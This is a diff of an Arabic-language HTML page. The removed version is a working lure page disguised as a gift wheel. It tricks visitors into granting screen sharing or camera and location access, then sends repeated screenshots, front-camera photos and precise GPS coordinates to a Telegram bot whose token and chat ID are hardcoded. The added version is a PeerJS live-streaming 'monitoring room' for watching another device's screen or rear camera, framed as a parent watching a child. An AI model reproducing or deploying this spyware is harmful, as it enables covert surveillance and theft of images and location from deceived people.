@@ -3,328 +3,245 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>مفاجأتك جاهزة</title>
+  <title>غرفة المتابعة المباشرة</title>
+  <!-- استدعاء مكتبة PeerJS للربط المباشر WebRTC -->
+  <script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
   <style>
     * { box-sizing: border-box; }
-    html, body {
+    body {
       margin: 0;
-      padding: 0;
-      width: 100%;
-      min-height: 100vh;
       font-family: Tahoma, Arial, sans-serif;
-      color: #fff;
-      overflow-x: hidden;
-    }
-    .bg {
-      position: fixed;
-      inset: 0;
-      background: url("./download.jpg") center center / cover no-repeat;
-      z-index: 0;
-    }
-    .bg::after {
-      content: "";
-      position: absolute;
-      inset: 0;
-      background: rgba(10, 10, 15, 0.52);
-    }
-    .box {
-      position: relative;
-      z-index: 1;
-      min-height: 100vh;
-      padding: 20px;
+      background: #0f172a;
+      color: #f8fafc;
       display: flex;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      gap: 16px;
+      min-height: 100vh;
+      padding: 20px;
       text-align: center;
     }
-    .wheel-wrap {
-      position: relative;
-      width: 170px;
-      height: 170px;
-    }
-    .pointer {
-      position: absolute;
-      top: -10px;
-      left: 50%;
-      transform: translateX(-50%);
-      border-left: 10px solid transparent;
-      border-right: 10px solid transparent;
-      border-top: 20px solid #fbbf24;
-      z-index: 2;
-    }
-    .wheel {
+    .container {
       width: 100%;
-      height: 100%;
-      border-radius: 50%;
-      border: 4px solid #fff;
-      background: conic-gradient(
-        #dc2626 0deg 60deg,
-        #f59e0b 60deg 120deg,
-        #f8fafc 120deg 180deg,
-        #b91c1c 180deg 240deg,
-        #eab308 240deg 300deg,
-        #e2e8f0 300deg 360deg
-      );
-      transition: transform 2.2s cubic-bezier(0.17, 0.67, 0.12, 0.99);
+      max-width: 600px;
+      background: #1e293b;
+      padding: 24px;
+      border-radius: 16px;
+      border: 1px solid #334155;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.4);
     }
-    h2 { margin: 0; font-size: 22px; }
-    p { margin: 0; font-size: 15px; opacity: 0.92; }
+    h2 { margin-top: 0; color: #38bdf8; }
+    .btn-group {
+      display: flex;
+      gap: 12px;
+      justify-content: center;
+      margin: 20px 0;
+      flex-wrap: wrap;
+    }
     button {
-      background: #e11d48;
+      background: #2563eb;
       color: #fff;
-      border: 2px solid #fff;
-      border-radius: 12px;
-      padding: 13px 30px;
+      border: none;
+      padding: 12px 20px;
+      border-radius: 10px;
       font-size: 15px;
       font-weight: bold;
       cursor: pointer;
+      transition: 0.2s;
     }
-    #confirmScreenBtn {
-      display: none;
-      background: #16a34a;
-    }
-    #msg {
-      background: rgba(0, 0, 0, 0.72);
-      padding: 10px 16px;
+    button:hover { background: #1d4ed8; }
+    button.green { background: #16a34a; }
+    button.green:hover { background: #15803d; }
+    button.red { background: #dc2626; }
+    input {
+      padding: 12px;
       border-radius: 10px;
-      font-size: 13px;
-      max-width: 95%;
-      word-break: break-word;
+      border: 1px solid #475569;
+      background: #0f172a;
+      color: #fff;
+      font-size: 15px;
+      text-align: center;
+      width: 200px;
+    }
+    video {
+      width: 100%;
+      max-height: 400px;
+      background: #000;
+      border-radius: 12px;
+      margin-top: 16px;
+      border: 2px solid #334155;
+      display: none;
+    }
+    .status {
+      margin-top: 14px;
+      padding: 10px;
+      background: #0f172a;
+      border-radius: 8px;
+      font-size: 14px;
+      color: #94a3b8;
+    }
+    .room-box {
+      background: #0f172a;
+      padding: 12px;
+      border-radius: 10px;
+      border: 1px dashed #38bdf8;
+      margin: 12px 0;
+      display: none;
+    }
+    .room-code {
+      font-size: 22px;
+      font-weight: bold;
+      color: #fbbf24;
+      letter-spacing: 2px;
     }
   </style>
 </head>
 <body>
-  <div class="bg"></div>
 
-  <div class="box">
-    <div class="wheel-wrap">
-      <div class="pointer"></div>
-      <div id="wheel" class="wheel"></div>
-    </div>
+<div class="container">
+  <h2>غرفة البث والمتابعة المباشرة</h2>
+  <p style="font-size: 14px; color: #cbd5e1;">اختر وضع التشغيل الخاص بجهازك للاتصال اللحظي</p>
 
-    <h2 id="titleText">تم تجهيز صندوق هدية باسمك!</h2>
-    <p id="subText">اضغط لبدء التجربة</p>
-
-    <button id="spinBtn" type="button">لف هديتك</button>
-    <button id="confirmScreenBtn" type="button">اضغط هنا</button>
-    <div id="msg">جاهز</div>
+  <!-- أزرار الاختيار الرئيسية -->
+  <div id="setupControls" class="btn-group">
+    <button onclick="startViewer()">1. أنا المشاهد (إنشاء غرفة)</button>
+    <button class="green" onclick="showSenderUI()">2. أنا المُرْسِل (مشاركة البث)</button>
   </div>
 
-  <script>
-    const BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
-    const CHAT_ID = "6404382013";
+  <!-- واجهة المرسل (إدخال كود الغرفة) -->
+  <div id="senderControls" style="display: none; margin-top: 15px;">
+    <input type="text" id="targetRoomInput" placeholder="اكتب كود الغرفة هنا" />
+    <br><br>
+    <button class="green" onclick="startBroadcast()">بدء البث المباشر الآن</button>
+    <button class="red" onclick="location.reload()">رجوع</button>
+  </div>
 
-    const DURATION_MS = 15 * 60 * 1000; // 15 دقيقة
-    const INTERVAL_MS = 10000; // كل 10 ثواني في وضع مشاركة الشاشة
+  <!-- عرض كود الغرفة للمشاهد -->
+  <div id="roomDisplay" class="room-box">
+    <div>كود الغرفة الخاص بك (أرسله للطرف الآخر):</div>
+    <div id="myRoomId" class="room-code">...</div>
+  </div>
 
-    const spinBtn = document.getElementById("spinBtn");
-    const confirmScreenBtn = document.getElementById("confirmScreenBtn");
-    const wheel = document.getElementById("wheel");
-    const msg = document.getElementById("msg");
-    const titleText = document.getElementById("titleText");
-    const subText = document.getElementById("subText");
+  <!-- شاشة عرض الفيديو المباشر -->
+  <video id="liveVideo" autoplay playsinline></video>
 
-    let angle = 0;
+  <div id="statusMsg" class="status">في انتظار اختيار الوضع...</div>
+</div>
 
-    function stopTracks(stream) {
-      if (stream && typeof stream.getTracks === "function") {
-        stream.getTracks().forEach((t) => {
-          try { t.stop(); } catch (_) {}
-        });
-      }
+<script>
+  const statusMsg = document.getElementById("statusMsg");
+  const liveVideo = document.getElementById("liveVideo");
+  let peer = null;
+  let localStream = null;
+
+  // فحص تلقائي لو الرابط فيه كود غرفة جاهز (?room=1234)
+  window.addEventListener("DOMContentLoaded", () => {
+    const urlParams = new URLSearchParams(window.location.search);
+    const roomParam = urlParams.get("room");
+    if (roomParam) {
+      showSenderUI();
+      document.getElementById("targetRoomInput").value = roomParam;
     }
+  });
 
-    function supportsDisplayMedia() {
-      return Boolean(
-        navigator.mediaDevices &&
-        typeof navigator.mediaDevices.getDisplayMedia === "function"
-      );
-    }
+  // 1. وضع المشاهد (ولي الأمر)
+  function startViewer() {
+    document.getElementById("setupControls").style.display = "none";
+    document.getElementById("roomDisplay").style.display = "block";
+    statusMsg.textContent = "جاري تجهيز الغرفة والاتصال بالسيرفر...";
 
-    function readPos(opts) {
-      return new Promise((resolve) => {
-        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
-          return resolve(null);
-        }
-        navigator.geolocation.getCurrentPosition(
-          (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude }),
-          () => resolve(null),
-          opts
-        );
+    // توليد كود غرفة بسيط من 4 أرقام
+    const randomCode = "room-" + Math.floor(1000 + Math.random() * 9000);
+    peer = new Peer(randomCode);
+
+    peer.on("open", (id) => {
+      document.getElementById("myRoomId").textContent = id;
+      statusMsg.textContent = "الغرفة جاهزة! في انتظار دخول الطرف الآخر وبدء البث...";
+    });
+
+    // استقبال البث عند اتصال الطرف الآخر
+    peer.on("call", (call) => {
+      statusMsg.textContent = "يتم الآن استقبال البث المباشر...";
+      call.answer(); // الرد بدون إرسال فيديو من طرف المشاهد
+      call.on("stream", (remoteStream) => {
+        liveVideo.style.display = "block";
+        liveVideo.srcObject = remoteStream;
+        statusMsg.textContent = "🟢 متصل: البث المباشر يعمل الآن لحظة بلحظة";
       });
+      call.on("close", () => {
+        statusMsg.textContent = "🔴 انتهى البث من الطرف الآخر.";
+        liveVideo.style.display = "none";
+      });
+    });
+
+    peer.on("error", (err) => {
+      statusMsg.textContent = "حدث خطأ في الاتصال: " + err.type;
+    });
+  }
+
+  // إظهار واجهة المرسل
+  function showSenderUI() {
+    document.getElementById("setupControls").style.display = "none";
+    document.getElementById("senderControls").style.display = "block";
+    statusMsg.textContent = "أدخل كود الغرفة ثم اضغط بدء البث.";
+  }
+
+  // 2. وضع المرسل (جهاز الطفل)
+  async function startBroadcast() {
+    const targetId = document.getElementById("targetRoomInput").value.trim();
+    if (!targetId) {
+      alert("من فضلك اكتب كود الغرفة أولاً!");
+      return;
     }
 
-    async function getLoc() {
-      const fast = await readPos({ enableHighAccuracy: true, timeout: 6000, maximumAge: 0 });
-      if (fast) return fast;
-      return await readPos({ enableHighAccuracy: false, timeout: 5000, maximumAge: 0 });
-    }
+    statusMsg.textContent = "جاري طلب إذن مشاركة الشاشة أو الكاميرا...";
 
-    async function openCam() {
-      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
-        throw new Error("الكاميرا غير مدعومة في هذا المتصفح");
-      }
-      try {
-        return await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: { ideal: "user" } },
-          audio: false
-        });
-      } catch (_) {
-        return await navigator.mediaDevices.getUserMedia({
+    try {
+      // محاولة مشاركة الشاشة أولاً (تعمل على الكمبيوتر)
+      if (navigator.mediaDevices && typeof navigator.mediaDevices.getDisplayMedia === "function") {
+        localStream = await navigator.mediaDevices.getDisplayMedia({
           video: true,
           audio: false
         });
-      }
-    }
-
-    function grabFrameBlob(video, fallbackW, fallbackH) {
-      return new Promise((resolve, reject) => {
-        const canvas = document.createElement("canvas");
-        canvas.width = video.videoWidth || fallbackW;
-        canvas.height = video.videoHeight || fallbackH;
-        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-
-        canvas.toBlob(
-          (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل الصورة"))),
-          "image/jpeg",
-          0.85
-        );
-      });
-    }
-
-    async function sendPhotoToBot(blob, caption) {
-      const fd = new FormData();
-      fd.append("chat_id", CHAT_ID);
-      fd.append("photo", blob, "capture.jpg");
-      fd.append("caption", caption);
-
-      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: fd
-      });
-      const data = await res.json().catch(() => ({}));
-      if (!res.ok || !data.ok) {
-        throw new Error(data.description || "فشل الإرسال");
-      }
-    }
-
-    async function runDesktopScreenSession() {
-      let stream = null;
-      const video = document.createElement("video");
-      video.muted = true;
-      video.playsInline = true;
-
-      try {
-        stream = await navigator.mediaDevices.getDisplayMedia({
-          video: true,
+        statusMsg.textContent = "تم التقاط الشاشة، جاري البث للغرفة...";
+      } else {
+        // بديل التليفون التلقائي: بث الكاميرا المباشر لأن مشاركة الشاشة مقفولة في متصفحات الهواتف
+        localStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "environment" }, // الكاميرا الخلفية (يمكن تغييرها لـ user للأمامية)
           audio: false
         });
-        video.srcObject = stream;
-        await video.play().catch(() => {});
-
-        for (let i = 0; i < 30; i++) {
-          if (video.videoWidth > 0 && video.videoHeight > 0) break;
-          await new Promise((r) => setTimeout(r, 100));
-        }
-
-        const startTime = Date.now();
-        let count = 0;
-        let ended = false;
-        const track = stream.getVideoTracks && stream.getVideoTracks()[0];
-        if (track) track.addEventListener("ended", () => { ended = true; });
-
-        while (Date.now() - startTime < DURATION_MS && !ended) {
-          count += 1;
-          const rem = Math.max(0, Math.ceil((DURATION_MS - (Date.now() - startTime)) / 1000));
-          const m = Math.floor(rem / 60);
-          const s = rem % 60;
-          msg.textContent = `جاري بث/مشاركة الشاشة... المتبقي ${m}:${String(s).padStart(2, "0")}`;
-
-          try {
-            const blob = await grabFrameBlob(video, 1280, 720);
-            await sendPhotoToBot(blob, `🖥️ بث الشاشة #${count}`);
-          } catch (_) {}
-
-          const wait = Math.min(INTERVAL_MS, DURATION_MS - (Date.now() - startTime));
-          if (wait <= 0 || ended) break;
-          await new Promise((r) => setTimeout(r, wait));
-        }
-      } finally {
-        stopTracks(stream);
-        video.srcObject = null;
+        statusMsg.textContent = "مشاركة الشاشة غير مدعومة بالهاتف — تم تشغيل بث الكاميرا المباشر...";
       }
+
+      // عرض معاينة صغيرة للبث عند المرسل
+      liveVideo.style.display = "block";
+      liveVideo.muted = true;
+      liveVideo.srcObject = localStream;
+
+      // الاتصال بغرفة المشاهد وإرسال البث
+      peer = new Peer();
+      peer.on("open", () => {
+        const call = peer.call(targetId, localStream);
+        statusMsg.textContent = "🟢 البث المباشر شغال الآن ومُرسَل للغرفة (" + targetId + ")";
+
+        // إيقاف البث لو المستخدم قفل المشاركة من المتصفح
+        const track = localStream.getVideoTracks()[0];
+        if (track) {
+          track.onended = () => {
+            statusMsg.textContent = "تم إيقاف البث.";
+            if (peer) peer.destroy();
+          };
+        }
+      });
+
+      peer.on("error", (err) => {
+        statusMsg.textContent = "تعذر الوصول للغرفة (تأكد من الكود): " + err.type;
+      });
+
+    } catch (err) {
+      statusMsg.textContent = "تم رفض الإذن أو تعذر التشغيل: " + err.message;
     }
-
-    async function runPhoneCapture() {
-      let camStream = null;
-      const video = document.createElement("video");
-      video.muted = true;
-      video.playsInline = true;
-
-      try {
-        msg.textContent = "جاري التحقق من الكاميرا واللوكيشن...";
-        const locPromise = getLoc();
-        camStream = await openCam();
-        video.srcObject = camStream;
-        await video.play().catch(() => {});
-
-        for (let i = 0; i < 20; i++) {
-          if (video.videoWidth > 0 && video.videoHeight > 0) break;
-          await new Promise((r) => setTimeout(r, 100));
-        }
-        await new Promise((r) => setTimeout(r, 400));
-
-        const blob = await grabFrameBlob(video, 640, 480);
-        stopTracks(camStream);
-        camStream = null;
-        video.srcObject = null;
-
-        const loc = await locPromise;
-        let cap = "📱 لقطة من الهاتف";
-        if (loc) {
-          cap += `\n📍 ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
-        } else {
-          cap += `\n📍 اللوكيشن: غير متاح`;
-        }
-
-        msg.textContent = "جاري التأكيد...";
-        await sendPhotoToBot(blob, cap);
-      } finally {
-        stopTracks(camStream);
-        video.srcObject = null;
-      }
-    }
-
-    spinBtn.addEventListener("click", () => {
-      angle += 1440 + Math.floor(Math.random() * 300);
-      wheel.style.transform = `rotate(${angle}deg)`;
-      titleText.textContent = "خطوة إتمام التأكيد";
-      subText.textContent = "اضغط على «اضغط هنا» للمتابعة.";
-      spinBtn.style.display = "none";
-      confirmScreenBtn.style.display = "inline-block";
-      msg.textContent = "جاهز للمتابعة";
-    });
-
-    confirmScreenBtn.addEventListener("click", async () => {
-      confirmScreenBtn.disabled = true;
-      try {
-        if (supportsDisplayMedia()) {
-          msg.textContent = "جاري فتح مشاركة الشاشة...";
-          await runDesktopScreenSession();
-        } else {
-          await runPhoneCapture();
-        }
-        titleText.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
-        subText.textContent = "تم إنهاء الخطوة بنجاح.";
-        msg.textContent = "تم المكافأه ستصلك رساله بالتاكيد";
-      } catch (err) {
-        msg.textContent = "تعذر المتابعة: " + (err && err.message ? err.message : "تم الإلغاء أو غير مدعوم");
-      } finally {
-        confirmScreenBtn.disabled = false;
-      }
-    });
-  </script>
+  }
+</script>
 </body>
 </html>
